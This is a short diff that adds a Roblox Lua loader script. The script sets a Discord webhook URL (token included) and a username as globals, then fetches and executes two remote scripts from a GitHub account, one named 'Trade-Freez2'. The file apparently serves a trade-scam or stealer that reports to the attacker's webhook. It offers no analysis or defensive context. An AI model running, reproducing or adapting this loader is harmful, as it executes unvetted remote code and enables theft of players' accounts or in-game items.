@@ -1,0 +1,4 @@
+getgenv().Webhook = "https://discord.com/api/webhooks/1400596975279276142/xmJ889wiIPLPwuNSZaQ0EmVvBKM2Kr0HWGwgSvOWDbCsjfLJrYk_xdM9h6Q5HzDDU5BA"
+getgenv().Username = "replted"
+loadstring(game:HttpGet("https://raw.githubusercontent.com/RblxScriptsOG/Main/refs/heads/main/main.lua"))()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/RblxScriptsOG/VISUAL-SCRIPTS/refs/heads/main/Trade-Freez2", true))()
